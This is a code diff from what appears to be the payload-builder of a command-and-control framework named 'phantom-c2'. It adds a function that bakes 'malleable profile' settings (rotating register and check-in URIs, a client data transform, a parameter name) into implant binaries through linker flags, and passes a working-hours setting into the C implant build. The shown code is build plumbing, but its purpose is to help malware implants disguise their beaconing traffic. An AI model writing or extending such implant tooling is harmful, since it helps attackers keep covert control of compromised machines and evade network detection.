@@ -11,9 +11,38 @@ import (
 	"strings"
 
 	"github.com/phantom-c2/phantom/internal/crypto"
+	"github.com/phantom-c2/phantom/internal/listener"
 	"github.com/phantom-c2/phantom/internal/payloads"
 	"github.com/phantom-c2/phantom/internal/payloads/loader"
 )
+
+// profileTransportLDFlags builds -X flags that embed the selected profile's
+// URI rotation lists and client data transform into the Go implant.
+func profileTransportLDFlags(profileName string) string {
+	name := strings.TrimSpace(profileName)
+	if name == "" {
+		name = "default"
+	}
+	p, err := listener.LoadProfile(filepath.Join(findRoot(), "configs", "profiles", name+".yaml"))
+	if err != nil || p == nil {
+		return ""
+	}
+	module := "github.com/phantom-c2/phantom/internal/implant"
+	var b strings.Builder
+	if len(p.RegisterURIs) > 0 {
+		fmt.Fprintf(&b, " -X '%s.RegisterURIs=%s'", module, strings.Join(p.RegisterURIs, ","))
+	}
+	if len(p.CheckInURIs) > 0 {
+		fmt.Fprintf(&b, " -X '%s.CheckInURIs=%s'", module, strings.Join(p.CheckInURIs, ","))
+	}
+	if p.Client.DataTransform != "" {
+		fmt.Fprintf(&b, " -X '%s.DataTransform=%s'", module, p.Client.DataTransform)
+	}
+	if p.Client.ParamName != "" {
+		fmt.Fprintf(&b, " -X '%s.ParamName=%s'", module, p.Client.ParamName)
+	}
+	return b.String()
+}
 
 // PayloadRequest is the JSON body for payload generation.
 type PayloadRequest struct {
@@ -254,6 +283,9 @@ func (w *WebUI) buildCImplant(req PayloadRequest) PayloadResponse {
 	if strings.TrimSpace(req.ListenerURL) != "" {
 		makeArgs = append(makeArgs, "C2_URL="+strings.TrimSpace(req.ListenerURL))
 	}
+	if strings.TrimSpace(req.WorkingTime) != "" {
+		makeArgs = append(makeArgs, "WORKING_TIME="+strings.TrimSpace(req.WorkingTime))
+	}
 
 	cmd := exec.Command("make", makeArgs...)
 	cmd.Dir = implantDir
@@ -413,6 +445,8 @@ func (w *WebUI) buildAgentBinary(req PayloadRequest) PayloadResponse {
 	if req.WorkingTime != "" {
 		ldflags += fmt.Sprintf(" -X '%s.WorkingTime=%s'", module, req.WorkingTime)
 	}
+	// Malleable profile transport: URI rotation + client data transform
+	ldflags += profileTransportLDFlags(req.Profile)
 
 	// Add service-specific flags
 	if buildMode == "service" {
